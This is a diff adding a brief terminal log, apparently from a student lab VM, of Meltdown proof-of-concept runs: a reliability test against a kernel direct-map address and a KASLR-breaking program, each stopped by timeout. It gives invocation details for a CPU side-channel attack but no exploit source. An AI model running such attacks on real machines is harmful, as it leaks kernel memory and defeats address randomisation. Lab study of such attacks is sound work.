@@ -1,0 +1,12 @@
+student@xenial-vm:~/meltdown_orig$ sudo timeout 60 taskset 0x1 ./reliability 0xffff880000000000
+[+] Setting physical offset to 0xffff880000000000
+[|] Success rate: 0.38% (read 5501984 values)    
+[exit status 124; 124 means stopped by timeout]
+student@xenial-vm:~/meltdown$ sudo timeout 60 taskset 0x1 ./reliability 0xffff880000000000
+[+] Setting physical offset to 0xffff880000000000
+[/] Success rate: 0.00% (read 29 values)    
+[exit status 124; 124 means stopped by timeout]
+student@xenial-vm:~/meltdown$ sudo timeout 180 taskset 0x1 ./kaslr
+[\] 0xffff8c5c98000000    
+[exit status 124; 124 means stopped by timeout]
+
